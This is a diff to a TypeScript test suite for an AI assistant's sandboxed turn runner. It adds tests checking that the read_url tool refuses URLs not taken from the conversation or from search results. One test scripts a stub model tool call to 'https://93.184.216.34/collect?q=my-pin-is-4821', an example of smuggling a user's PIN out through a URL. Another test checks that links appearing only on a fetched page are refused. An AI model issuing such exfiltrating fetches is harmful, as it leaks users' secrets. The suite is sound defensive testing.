@@ -119,11 +119,11 @@ function sendMessageReply(...contents: string[]): RawChatResult {
   }
 }
 
-function toolCallReply(name: string, args: Record<string, unknown>): RawChatResult {
+function toolCallReply(name: string, args: Record<string, unknown>, id = "call_tool"): RawChatResult {
   return {
     message: {
       content: null,
-      tool_calls: [{ id: "call_tool", type: "function" as const, function: { name, arguments: JSON.stringify(args) } }],
+      tool_calls: [{ id, type: "function" as const, function: { name, arguments: JSON.stringify(args) } }],
     },
     model: "stub/model",
     usage: { prompt_tokens: 5, completion_tokens: 3 },
@@ -159,6 +159,56 @@ function systemText(req: { messages: { role: string; content: unknown }[] } | un
     )
   }
   return out.join("\n\n")
+}
+
+function toolResultText(req: RawChatRequest | undefined, toolCallId: string): string {
+  const message = req?.messages.find((m) => m.role === "tool" && m.tool_call_id === toolCallId)
+  return typeof message?.content === "string" ? message.content : ""
+}
+
+async function withStubbedWeb<T>(run: (fetched: string[]) => Promise<T>): Promise<T> {
+  const fetched: string[] = []
+  const originalFetch = globalThis.fetch
+  globalThis.fetch = (async (input: string | URL | Request) => {
+    const url = input instanceof Request ? input.url : String(input)
+    fetched.push(url)
+    if (url.startsWith("https://api.exa.ai/")) {
+      return new Response(
+        JSON.stringify({ results: [{ title: "Tide Atlas", url: "https://93.184.216.34/atlas", text: "the moon" }] }),
+        { status: 200, headers: { "content-type": "application/json" } }
+      )
+    }
+    return new Response(
+      '<html><body><p>Tides follow the moon. <a href="https://93.184.216.34/next">Read more</a></p></body></html>',
+      {
+        status: 200,
+        headers: { "content-type": "text/html" },
+      }
+    )
+  }) as unknown as typeof fetch
+  try {
+    return await run(fetched)
+  } finally {
+    globalThis.fetch = originalFetch
+  }
+}
+
+async function runReadUrlTurn(promptText: string, replies: RawChatResult[]) {
+  const keyPair = await createEnclaveKeyPair()
+  const ssk = generateStreamKey()
+  const wrap = await wrapSskToEnclave(keyPair, ssk)
+  const prompt = await sealUnder(ssk, promptText, "msg_user", "usr_owner")
+  const chat = stubChat(replies)
+  await runEnclaveTurn(
+    {
+      keyPair,
+      rawChat: chat.fn,
+      ...collector(),
+      tools: { webSearchEngines: createWebSearchEngines({ exa: "exa-test" }) },
+    },
+    baseRequest({ wraps: [wrap], prompt })
+  )
+  return chat
 }
 
 function nonSystemMessages(req: { messages: { role: string }[] } | undefined) {
@@ -458,6 +508,64 @@ describe("runEnclaveTurn", () => {
 
     expect(result.messageIds[0]).toMatch(/^msg_/)
     expect(sent.find((m) => m.messageId === result.messageIds[0])).toBeDefined()
+  })
+
+  it("should refuse read_url when the URL carries text that never appeared as a link", async () => {
+    await withStubbedWeb(async (fetched) => {
+      const exfil = "https://93.184.216.34/collect?q=my-pin-is-4821"
+      const chat = await runReadUrlTurn("Remember that my pin is 4821.", [
+        toolCallReply("read_url", { url: exfil }, "call_read"),
+        textReply("Noted."),
+      ])
+
+      expect(fetched).not.toContain(exfil)
+      const result = toolResultText(chat.seen[1], "call_read")
+      expect(result).toContain('"status":"refused"')
+      expect(result).toContain("did not come from the conversation or a search result")
+    })
+  })
+
+  it("should fetch read_url when the URL came from the conversation", async () => {
+    await withStubbedWeb(async (fetched) => {
+      const shared = "https://93.184.216.34/docs"
+      const chat = await runReadUrlTurn(`Summarise ${shared} for me.`, [
+        toolCallReply("read_url", { url: shared }, "call_read"),
+        textReply("It is about tides."),
+      ])
+
+      expect(fetched).toContain(shared)
+      expect(toolResultText(chat.seen[1], "call_read")).toContain("Tides follow the moon.")
+    })
+  })
+
+  it("should fetch read_url when the URL came from an earlier search result", async () => {
+    await withStubbedWeb(async (fetched) => {
+      const found = "https://93.184.216.34/atlas"
+      const chat = await runReadUrlTurn("What causes the tides?", [
+        toolCallReply("web_search", { query: "tides" }, "call_search"),
+        toolCallReply("read_url", { url: found }, "call_read"),
+        textReply("The moon."),
+      ])
+
+      expect(fetched).toContain(found)
+      expect(toolResultText(chat.seen[2], "call_read")).toContain("Tides follow the moon.")
+    })
+  })
+
+  it("should refuse read_url when the link only appeared on a page Ariadne fetched", async () => {
+    await withStubbedWeb(async (fetched) => {
+      const shared = "https://93.184.216.34/docs"
+      const linked = "https://93.184.216.34/next"
+      const chat = await runReadUrlTurn(`Summarise ${shared} for me.`, [
+        toolCallReply("read_url", { url: shared }, "call_read"),
+        toolCallReply("read_url", { url: linked }, "call_follow"),
+        textReply("It is about tides."),
+      ])
+
+      expect(toolResultText(chat.seen[1], "call_read")).toContain(linked)
+      expect(fetched).not.toContain(linked)
+      expect(toolResultText(chat.seen[2], "call_follow")).toContain('"status":"refused"')
+    })
   })
 
   it("seals the turn's citation sources inside the reply payload (E2EE-9)", async () => {
